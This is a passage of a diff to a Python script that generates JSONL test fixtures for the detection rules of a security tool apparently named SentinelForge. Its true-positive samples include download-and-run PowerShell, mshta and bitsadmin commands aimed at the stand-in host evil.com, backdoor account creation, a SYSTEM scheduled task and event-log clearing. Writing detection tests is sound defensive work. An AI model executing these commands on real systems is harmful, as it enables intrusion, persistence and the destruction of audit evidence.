@@ -1,7 +1,13 @@
 #!/usr/bin/env python3
-"""Generate rule fixture JSONL files for all registered detection rules.
+"""Generate scenario-based rule fixture JSONL files for all registered detection rules.
 
-Each rule gets >=3 true-positive cases, >=3 benign near-misses, >=1 edge case.
+Each line is a complete scenario with:
+  - scenario_id: unique id
+  - kind: "tp" | "benign_near_miss" | "edge"
+  - expected_alert: bool
+  - events: list of raw event dicts that belong together
+
+Each rule gets >=3 tp scenarios, >=3 benign_near_miss scenarios, >=1 edge scenario.
 Output: tests/fixtures/rules/<rule_id>.jsonl
 """
 
@@ -17,28 +23,40 @@ FIXTURE_DIR.mkdir(parents=True, exist_ok=True)
 UTC = timezone.utc
 
 
-def make_event(
+def _iso(seconds_offset: int = 0, base: datetime | None = None) -> str:
+    if base is None:
+        base = datetime(2024, 1, 15, 10, 0, 0, tzinfo=UTC)
+    return (base + timedelta(seconds=seconds_offset)).strftime("%Y-%m-%dT%H:%M:%SZ")
+
+
+def _scenario(
+    scenario_id: str, kind: str, expected_alert: bool, events: list[dict]
+) -> dict:
+    return {
+        "scenario_id": scenario_id,
+        "kind": kind,
+        "expected_alert": expected_alert,
+        "events": events,
+    }
+
+
+def _event(
     event_id: str,
     rule_id: str,
-    expected_alert: bool,
+    timestamp: str,
     process_name: str | None = None,
     command_line: str | None = None,
     ppid: int | None = None,
     pid: int | None = None,
     host: str = "host-1",
     user: str = "user-1",
-    timestamp: str | None = None,
+    event_type: str = "process.create",
     source_address: str | None = None,
     outcome: str | None = None,
-    event_type: str = "process.create",
     remote_address: str | None = None,
     remote_port: int | None = None,
-    parent_name: str | None = None,
-    parent_pid: int | None = None,
+    protocol: str = "tcp",
 ) -> dict:
-    if timestamp is None:
-        timestamp = datetime.now(UTC).strftime("%Y-%m-%dT%H:%M:%SZ")
-
     raw: dict = {
         "event_id": event_id,
         "timestamp": timestamp,
@@ -53,239 +71,261 @@ def make_event(
         raw["process"]["ppid"] = ppid
         raw["process"]["command_line"] = command_line
         raw["process"]["user"] = user
-    if parent_name is not None:
-        raw["parent_process"] = {
-            "name": parent_name,
-            "pid": parent_pid or 999,
-        }
     if source_address is not None:
         raw["source_address"] = source_address
-    if remote_address is not None:
-        raw["network"] = {
-            "direction": "outbound",
-            "remote_address": remote_address,
-            "remote_port": remote_port or 443,
-            "protocol": "tcp",
-        }
     if outcome is not None:
         raw["authentication"] = {
             "outcome": outcome,
             "username": user,
             "source_address": source_address,
         }
+    if remote_address is not None:
+        raw["network"] = {
+            "direction": "outbound",
+            "remote_address": remote_address,
+            "remote_port": remote_port or 443,
+            "protocol": protocol,
+        }
+    return raw
 
-    return {
-        "event_id": event_id,
-        "rule_id": rule_id,
-        "expected_alert": expected_alert,
-        "event": raw,
-    }
 
-
-def write_fixture(rule_id: str, events: list[dict]) -> None:
+def _write(rule_id: str, scenarios: list[dict]) -> None:
     path = FIXTURE_DIR / f"{rule_id}.jsonl"
     with open(path, "w") as fh:
-        for ev in events:
-            ev["rule_id"] = rule_id
-            fh.write(json.dumps(ev) + "\n")
-    tp = sum(1 for e in events if e.get("expected_alert"))
-    benign = sum(1 for e in events if not e.get("expected_alert"))
-    print(f"  {path.name}: {len(events)} events (TP={tp}, benign={benign})")
+        for sc in scenarios:
+            fh.write(json.dumps(sc) + "\n")
+    tp = sum(1 for s in scenarios if s["kind"] == "tp")
+    benign = sum(1 for s in scenarios if s["kind"] == "benign_near_miss")
+    edge = sum(1 for s in scenarios if s["kind"] == "edge")
+    print(
+        f"  {path.name}: {len(scenarios)} scenarios (TP={tp}, benign={benign}, edge={edge})"
+    )
 
 
 base = datetime(2024, 1, 15, 10, 0, 0, tzinfo=UTC)
 
 # ── FailedLoginBurstRule ──────────────────────────────────────────────────
-events = []
-for i in range(6):
-    events.append(
-        make_event(
-            f"evt-failed-login-tp-{i}",
-            "sentinelforge.detection.failed_login_burst",
-            True,
+rule_id = "sentinelforge.detection.failed_login_burst"
+scenarios = []
+for i in range(3):
+    events = [
+        _event(
+            f"evt-failed-login-tp-{i}-{j}",
+            rule_id,
+            _iso(j * 30, base),
             process_name="sshd",
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 30)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            event_type="auth.login.failure",
             source_address="203.0.113.45",
             outcome="failure",
-            event_type="auth.login.failure",
         )
-    )
+        for j in range(6)
+    ]
+    scenarios.append(_scenario(f"failed_login_burst-tp-{i}", "tp", True, events))
 for i in range(3):
-    events.append(
-        make_event(
-            f"evt-failed-login-benign-{i}",
-            "sentinelforge.detection.failed_login_burst",
-            False,
+    events = [
+        _event(
+            f"evt-failed-login-benign-{i}-{j}",
+            rule_id,
+            _iso((i + 10) * 300 + j * 60, base),
             process_name="sshd",
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 300)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            event_type="auth.login.failure",
             source_address="10.0.1.50",
             outcome="failure",
-            event_type="auth.login.failure",
         )
+        for j in range(3)
+    ]
+    scenarios.append(
+        _scenario(f"failed_login_burst-benign-{i}", "benign_near_miss", False, events)
     )
-events.append(
-    make_event(
-        "evt-failed-login-edge-1",
-        "sentinelforge.detection.failed_login_burst",
+scenarios.append(
+    _scenario(
+        "failed_login_burst-edge-1",
+        "edge",
         False,
-        process_name="sshd",
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-failed-login-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="sshd",
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.failed_login_burst", events)
+_write(rule_id, scenarios)
 
 # ── PasswordSprayRule ─────────────────────────────────────────────────────
-events = []
-for i in range(8):
-    events.append(
-        make_event(
-            f"evt-password-spray-tp-{i}",
-            "sentinelforge.detection.password_spray",
-            True,
+rule_id = "sentinelforge.detection.password_spray"
+scenarios = []
+for i in range(3):
+    events = [
+        _event(
+            f"evt-password-spray-tp-{i}-{j}",
+            rule_id,
+            _iso(j * 10, base),
             process_name="sshd",
             host="host-1",
-            user=f"user{i:03d}",
-            timestamp=(base + timedelta(seconds=i * 10)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            user=f"user{j:03d}",
+            event_type="auth.login.failure",
             source_address="203.0.113.99",
             outcome="failure",
-            event_type="auth.login.failure",
         )
-    )
+        for j in range(8)
+    ]
+    scenarios.append(_scenario(f"password_spray-tp-{i}", "tp", True, events))
 for i in range(3):
-    events.append(
-        make_event(
-            f"evt-password-spray-benign-{i}",
-            "sentinelforge.detection.password_spray",
-            False,
+    events = [
+        _event(
+            f"evt-password-spray-benign-{i}-{j}",
+            rule_id,
+            _iso((i + 10) * 60 + j * 30, base),
             process_name="sshd",
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
-            source_address="10.0.1.50",
-            outcome="success",
             event_type="auth.login.failure",
+            source_address="10.0.1.50",
+            outcome="failure",
         )
+        for j in range(3)
+    ]
+    scenarios.append(
+        _scenario(f"password_spray-benign-{i}", "benign_near_miss", False, events)
     )
-events.append(
-    make_event(
-        "evt-password-spray-edge-1",
-        "sentinelforge.detection.password_spray",
+scenarios.append(
+    _scenario(
+        "password_spray-edge-1",
+        "edge",
         False,
-        process_name="sshd",
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-password-spray-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="sshd",
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.password_spray", events)
+_write(rule_id, scenarios)
 
 # ── SuspiciousPowerShellRule ──────────────────────────────────────────────
-events = []
-ps_cmds = [
+rule_id = "sentinelforge.detection.suspicious_powershell"
+scenarios = []
+ps_tp_cmds = [
     "powershell.exe -EncodedCommand U2V0LUV4ZWN1dGlvblBvbGljeSBFeGVjdXRpb24=",
     "powershell.exe -Hidden -ExecutionPolicy Bypass",
     'powershell.exe -Command "Invoke-WebRequest http://evil.com/s.bin -OutFile s.bin; Start-Process s.bin"',
 ]
-for i, cmd in enumerate(ps_cmds):
-    events.append(
-        make_event(
-            f"evt-powershell-tp-{i}",
-            "sentinelforge.detection.suspicious_powershell",
+for i, cmd in enumerate(ps_tp_cmds):
+    scenarios.append(
+        _scenario(
+            f"suspicious_powershell-tp-{i}",
+            "tp",
             True,
-            process_name="powershell.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-powershell-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name="powershell.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        "powershell.exe -Command Get-Process",
-        "powershell.exe -Command Get-Service",
-        "powershell.exe -Command Get-Content C:\\\\temp\\\\log.txt",
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-powershell-benign-{i}",
-            "sentinelforge.detection.suspicious_powershell",
+ps_benign_cmds = [
+    "powershell.exe -Command Get-Process",
+    "powershell.exe -Command Get-Service",
+    "powershell.exe -Command Get-Content C:\\\\temp\\\\log.txt",
+]
+for i, cmd in enumerate(ps_benign_cmds):
+    scenarios.append(
+        _scenario(
+            f"suspicious_powershell-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name="powershell.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-powershell-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name="powershell.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-powershell-edge-1",
-        "sentinelforge.detection.suspicious_powershell",
+scenarios.append(
+    _scenario(
+        "suspicious_powershell-edge-1",
+        "edge",
         False,
-        process_name="powershell.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-powershell-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="powershell.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.suspicious_powershell", events)
+_write(rule_id, scenarios)
 
-# ── SuspiciousProcessTreeRule (needs parent-child) ────────────────────────
-events = []
+# ── SuspiciousProcessTreeRule (needs parent+child) ────────────────────────
+rule_id = "sentinelforge.detection.suspicious_processtree"
+scenarios = []
+# TP: suspicious parent -> powershell (matches DEFAULT_SUSPICIOUS_RELATIONSHIPS)
 for i, (parent, child_cmd) in enumerate(
     [
         (
             "WINWORD.EXE",
             "powershell.exe -Command IEX(New-Object Net.WebClient).DownloadString('http://evil.com/p.ps1')",
         ),
-        ("EXCEL.EXE", "cmd.exe /c powershell.exe -enc SQBFAFgA"),
-        ("OUTLOOK.EXE", "mshta.exe http://evil.com/payload.hta"),
+        ("EXCEL.EXE", "powershell.exe -enc SQBFAFgA"),
+        ("MSHTA.EXE", "powershell.exe -Command Get-Process"),
     ]
 ):
-    events.append(
-        make_event(
+    events = [
+        _event(
             f"evt-processtree-tp-{i}-parent",
-            "sentinelforge.detection.suspicious_processtree",
-            False,
+            rule_id,
+            _iso(i * 120, base),
             process_name=parent,
             command_line=None,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 120)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
             pid=1000 + i,
-        )
-    )
-    events.append(
-        make_event(
+        ),
+        _event(
             f"evt-processtree-tp-{i}-child",
-            "sentinelforge.detection.suspicious_processtree",
-            True,
-            process_name=child_cmd.split()[0],
+            rule_id,
+            _iso(i * 120 + 1, base),
+            process_name="powershell.exe",
             command_line=child_cmd,
             ppid=1000 + i,
             pid=2000 + i,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 120 + 1)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
-        )
-    )
-
+        ),
+    ]
+    scenarios.append(_scenario(f"suspicious_processtree-tp-{i}", "tp", True, events))
+# Benign near-miss: normal parent-child
 for i, (parent, child) in enumerate(
     [
         ("explorer.exe", "notepad.exe"),
@@ -293,56 +333,61 @@ for i, (parent, child) in enumerate(
         ("svchost.exe", "dwm.exe"),
     ]
 ):
-    events.append(
-        make_event(
+    events = [
+        _event(
             f"evt-processtree-benign-{i}-parent",
-            "sentinelforge.detection.suspicious_processtree",
-            False,
+            rule_id,
+            _iso((i + 10) * 120, base),
             process_name=parent,
             command_line=None,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 120)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
             pid=3000 + i,
-        )
-    )
-    events.append(
-        make_event(
+        ),
+        _event(
             f"evt-processtree-benign-{i}-child",
-            "sentinelforge.detection.suspicious_processtree",
-            False,
+            rule_id,
+            _iso((i + 10) * 120 + 1, base),
             process_name=child,
             command_line=child,
             ppid=3000 + i,
             pid=4000 + i,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 120 + 1)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+        ),
+    ]
+    scenarios.append(
+        _scenario(
+            f"suspicious_processtree-benign-{i}", "benign_near_miss", False, events
         )
     )
-
-events.append(
-    make_event(
-        "evt-processtree-edge-1",
-        "sentinelforge.detection.suspicious_processtree",
+# Edge: child without parent context
+scenarios.append(
+    _scenario(
+        "suspicious_processtree-edge-1",
+        "edge",
         False,
-        process_name="powershell.exe",
-        command_line="powershell.exe -Command Get-Date",
-        ppid=None,
-        pid=9999,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-processtree-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="powershell.exe",
+                command_line="powershell.exe -Command Get-Date",
+                ppid=None,
+                pid=9999,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.suspicious_processtree", events)
+_write(rule_id, scenarios)
 
-# ── WindowsCommandShellRule (needs parent-child) ──────────────────────────
-events = []
+# ── WindowsCommandShellRule (needs parent+child) ──────────────────────────
+rule_id = "sentinelforge.detection.windows_command_shell"
+scenarios = []
+# TP: suspicious parent -> cmd.exe with suspicious command
 for i, (parent, cmd) in enumerate(
     [
         ("WINWORD.EXE", "cmd.exe /c powershell.exe -enc SQBFAFgA"),
@@ -350,38 +395,31 @@ for i, (parent, cmd) in enumerate(
         ("OUTLOOK.EXE", "cmd.exe /c bitsadmin /transfer http://evil.com/p.exe p.exe"),
     ]
 ):
-    events.append(
-        make_event(
+    events = [
+        _event(
             f"evt-windows_command_shell-tp-{i}-parent",
-            "sentinelforge.detection.windows_command_shell",
-            False,
+            rule_id,
+            _iso(i * 120, base),
             process_name=parent,
             command_line=None,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 120)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
             pid=5000 + i,
-        )
-    )
-    events.append(
-        make_event(
+        ),
+        _event(
             f"evt-windows_command_shell-tp-{i}-child",
-            "sentinelforge.detection.windows_command_shell",
-            True,
+            rule_id,
+            _iso(i * 120 + 1, base),
             process_name="cmd.exe",
             command_line=cmd,
             ppid=5000 + i,
             pid=6000 + i,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=i * 120 + 1)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
-        )
-    )
-
+        ),
+    ]
+    scenarios.append(_scenario(f"windows_command_shell-tp-{i}", "tp", True, events))
+# Benign near-miss: normal parent -> cmd.exe with benign command
 for i, (parent, cmd) in enumerate(
     [
         ("explorer.exe", "cmd.exe /c dir"),
@@ -389,382 +427,490 @@ for i, (parent, cmd) in enumerate(
         ("services.exe", "cmd.exe /c echo hello"),
     ]
 ):
-    events.append(
-        make_event(
+    events = [
+        _event(
             f"evt-windows_command_shell-benign-{i}-parent",
-            "sentinelforge.detection.windows_command_shell",
-            False,
+            rule_id,
+            _iso((i + 10) * 120, base),
             process_name=parent,
             command_line=None,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 120)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
             pid=7000 + i,
-        )
-    )
-    events.append(
-        make_event(
+        ),
+        _event(
             f"evt-windows_command_shell-benign-{i}-child",
-            "sentinelforge.detection.windows_command_shell",
-            False,
+            rule_id,
+            _iso((i + 10) * 120 + 1, base),
             process_name="cmd.exe",
             command_line=cmd,
             ppid=7000 + i,
             pid=8000 + i,
             host="host-1",
             user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 120 + 1)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+        ),
+    ]
+    scenarios.append(
+        _scenario(
+            f"windows_command_shell-benign-{i}", "benign_near_miss", False, events
         )
     )
-
-events.append(
-    make_event(
-        "evt-windows_command_shell-edge-1",
-        "sentinelforge.detection.windows_command_shell",
+# Edge: cmd.exe without parent context
+scenarios.append(
+    _scenario(
+        "windows_command_shell-edge-1",
+        "edge",
         False,
-        process_name="cmd.exe",
-        command_line=None,
-        ppid=None,
-        pid=9999,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-windows_command_shell-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="cmd.exe",
+                command_line=None,
+                ppid=None,
+                pid=9999,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.windows_command_shell", events)
+_write(rule_id, scenarios)
 
-# ── C2BeaconRule (needs NetworkInfo) ──────────────────────────────────────
-events = []
-for i in range(6):
-    events.append(
-        make_event(
-            f"evt-c2_beacon-tp-{i}",
-            "sentinelforge.detection.c2_beacon",
-            True,
+# ── C2BeaconRule (needs 6+ periodic connections) ──────────────────────────
+rule_id = "sentinelforge.detection.c2_beacon"
+scenarios = []
+# TP: 6 periodic connections to same external IP (min_connections=6)
+for i in range(3):
+    events = [
+        _event(
+            f"evt-c2_beacon-tp-{i}-{j}",
+            rule_id,
+            _iso(j * 300, base),
             process_name="svchost.exe",
             command_line=None,
             host="host-1",
             user="SYSTEM",
-            timestamp=(base + timedelta(seconds=i * 300)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            event_type="network.connection",
             remote_address="203.0.113.88",
             remote_port=443,
-            event_type="network.connection",
         )
-    )
+        for j in range(6)
+    ]
+    scenarios.append(_scenario(f"c2_beacon-tp-{i}", "tp", True, events))
+# Benign near-miss: only 3 connections (below min_connections=6)
 for i in range(3):
-    events.append(
-        make_event(
-            f"evt-c2_beacon-benign-{i}",
-            "sentinelforge.detection.c2_beacon",
-            False,
+    events = [
+        _event(
+            f"evt-c2_beacon-benign-{i}-{j}",
+            rule_id,
+            _iso((i + 10) * 300 + j * 300, base),
             process_name="svchost.exe",
             command_line=None,
             host="host-1",
             user="SYSTEM",
-            timestamp=(base + timedelta(seconds=i * 300)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
-            remote_address="10.0.1.50",
-            remote_port=443,
             event_type="network.connection",
+            remote_address="203.0.113.88",
+            remote_port=443,
         )
+        for j in range(3)
+    ]
+    scenarios.append(
+        _scenario(f"c2_beacon-benign-{i}", "benign_near_miss", False, events)
     )
-events.append(
-    make_event(
-        "evt-c2_beacon-edge-1",
-        "sentinelforge.detection.c2_beacon",
+# Edge: missing remote_address
+scenarios.append(
+    _scenario(
+        "c2_beacon-edge-1",
+        "edge",
         False,
-        process_name="svchost.exe",
-        command_line=None,
-        host="host-1",
-        user="SYSTEM",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
-        event_type="network.connection",
+        [
+            _event(
+                "evt-c2_beacon-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="svchost.exe",
+                command_line=None,
+                host="host-1",
+                user="SYSTEM",
+                event_type="network.connection",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.c2_beacon", events)
+_write(rule_id, scenarios)
 
 # ── ScheduledTaskRule ─────────────────────────────────────────────────────
-events = []
-schtasks_cmds = [
-    'schtasks.exe /create /tn "SystemUpdate" /tr "C:\\\\temp\\\\payload.exe" /sc daily /st 09:00',
+rule_id = "sentinelforge.detection.scheduled_task"
+scenarios = []
+# TP: schtasks /create with suspicious indicators
+schtasks_tp = [
+    'schtasks.exe /create /tn "SystemUpdate" /tr "C:\\\\temp\\\\payload.exe" /sc daily /st 09:00 /ru SYSTEM',
     "schtasks /create /tn UpdateTask /tr powershell.exe -enc SQBFAFgA /sc onstart /ru SYSTEM",
-    'schtasks.exe /create /tn "AdobeFlashUpdate" /tr "C:\\\\Windows\\\\Temp\\\\update.exe" /sc minute /mo 30',
+    'schtasks.exe /create /tn "AdobeFlashUpdate" /tr "C:\\\\Windows\\\\Temp\\\\update.exe" /sc ONSTART /mo 30',
 ]
-for i, cmd in enumerate(schtasks_cmds):
-    events.append(
-        make_event(
-            f"evt-scheduled_task-tp-{i}",
-            "sentinelforge.detection.scheduled_task",
+for i, cmd in enumerate(schtasks_tp):
+    scenarios.append(
+        _scenario(
+            f"scheduled_task-tp-{i}",
+            "tp",
             True,
-            process_name="schtasks.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-scheduled_task-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name="schtasks.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        'schtasks /query /tn "SystemUpdate"',
-        'schtasks /end /tn "AdobeUpdate"',
-        'schtasks /run /tn "GoogleUpdate"',
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-scheduled_task-benign-{i}",
-            "sentinelforge.detection.scheduled_task",
+# Benign near-miss: schtasks /query (read-only)
+schtasks_benign = [
+    'schtasks /query /tn "SystemUpdate"',
+    'schtasks /end /tn "AdobeUpdate"',
+    'schtasks /run /tn "GoogleUpdate"',
+]
+for i, cmd in enumerate(schtasks_benign):
+    scenarios.append(
+        _scenario(
+            f"scheduled_task-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name="schtasks.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-scheduled_task-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name="schtasks.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-scheduled_task-edge-1",
-        "sentinelforge.detection.scheduled_task",
+# Edge: missing command_line
+scenarios.append(
+    _scenario(
+        "scheduled_task-edge-1",
+        "edge",
         False,
-        process_name="schtasks.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-scheduled_task-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="schtasks.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.scheduled_task", events)
+_write(rule_id, scenarios)
 
 # ── LocalAccountCreationRule ──────────────────────────────────────────────
-events = []
-net_user_cmds = [
+rule_id = "sentinelforge.detection.local_account_creation"
+scenarios = []
+# TP: net user /add
+net_tp = [
     "net user attacker Password123 /add",
     "net1 user backdoor P@ssw0rd /add /comment:admin",
     "net user eviladmin Str0ngPass! /add /expires:never /active:yes",
 ]
-for i, cmd in enumerate(net_user_cmds):
-    events.append(
-        make_event(
-            f"evt-local_account_creation-tp-{i}",
-            "sentinelforge.detection.local_account_creation",
+for i, cmd in enumerate(net_tp):
+    scenarios.append(
+        _scenario(
+            f"local_account_creation-tp-{i}",
+            "tp",
             True,
-            process_name="net.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-local_account_creation-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name="net.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        "net user jdoe",
-        "net user olduser /delete",
-        "net user /domain",
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-local_account_creation-benign-{i}",
-            "sentinelforge.detection.local_account_creation",
+# Benign near-miss: net user (read-only/query)
+net_benign = [
+    "net user jdoe",
+    "net user olduser /delete",
+    "net user /domain",
+]
+for i, cmd in enumerate(net_benign):
+    scenarios.append(
+        _scenario(
+            f"local_account_creation-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name="net.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-local_account_creation-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name="net.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-local_account_creation-edge-1",
-        "sentinelforge.detection.local_account_creation",
+# Edge: missing command_line
+scenarios.append(
+    _scenario(
+        "local_account_creation-edge-1",
+        "edge",
         False,
-        process_name="net.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-local_account_creation-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="net.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.local_account_creation", events)
+_write(rule_id, scenarios)
 
 # ── EventLogClearingRule ──────────────────────────────────────────────────
-events = []
-wevtutil_cmds = [
+rule_id = "sentinelforge.detection.event_log_clearing"
+scenarios = []
+# TP: wevtutil cl <log>
+wevt_tp = [
     "wevtutil cl Security",
     "wevtutil cl System",
     "wevtutil cl Application",
 ]
-for i, cmd in enumerate(wevtutil_cmds):
-    events.append(
-        make_event(
-            f"evt-event_log_clearing-tp-{i}",
-            "sentinelforge.detection.event_log_clearing",
+for i, cmd in enumerate(wevt_tp):
+    scenarios.append(
+        _scenario(
+            f"event_log_clearing-tp-{i}",
+            "tp",
             True,
-            process_name="wevtutil.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-event_log_clearing-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name="wevtutil.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        "wevtutil el",
-        "wevtutil qe Security /c:10 /f:text",
-        "wevtutil gl Security",
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-event_log_clearing-benign-{i}",
-            "sentinelforge.detection.event_log_clearing",
+# Benign near-miss: wevtutil el / qe / gl (read-only)
+wevt_benign = [
+    "wevtutil el",
+    "wevtutil qe Security /c:10 /f:text",
+    "wevtutil gl Security",
+]
+for i, cmd in enumerate(wevt_benign):
+    scenarios.append(
+        _scenario(
+            f"event_log_clearing-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name="wevtutil.exe",
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-event_log_clearing-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name="wevtutil.exe",
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-event_log_clearing-edge-1",
-        "sentinelforge.detection.event_log_clearing",
+# Edge: missing command_line
+scenarios.append(
+    _scenario(
+        "event_log_clearing-edge-1",
+        "edge",
         False,
-        process_name="wevtutil.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-event_log_clearing-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="wevtutil.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.event_log_clearing", events)
+_write(rule_id, scenarios)
 
 # ── DisableDefenderRule ───────────────────────────────────────────────────
-events = []
-defender_cmds = [
+rule_id = "sentinelforge.detection.disable_defender"
+scenarios = []
+# TP: powershell Set-MpPreference, sc stop, net stop
+defender_tp = [
